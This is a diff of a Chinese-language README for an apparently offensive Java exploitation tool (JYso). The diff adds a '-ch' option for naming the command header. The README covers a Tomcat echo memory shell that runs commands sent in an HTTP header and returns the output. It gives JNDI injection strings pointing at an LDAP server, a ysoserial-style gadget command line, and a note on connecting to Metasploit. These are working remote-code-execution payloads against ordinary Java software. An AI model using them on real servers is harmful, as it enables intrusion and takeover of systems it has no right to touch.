@@ -28,6 +28,8 @@
 
 使用时在 Header 中加入 `X-Token-Data` 也可以自行指定，其值为待执行的命令，命令执行结果将回显在 response 中。
 
+通过参数`-ch cmd`来自定义
+
 + JNDI-Injection-Exploit 用法：
 + 不需要参数时
 ```
@@ -36,12 +38,12 @@ ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho}
 
 + 需要参数时
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/LWNoIENvb2tpZXNz}
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/[base64_encoding:-ch cmd]}
 ```
 
 + ysoserial
 ```
-java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" -ch "cmd"
 ```
 
 - 支持tomcatBypass路由直接上线msf：
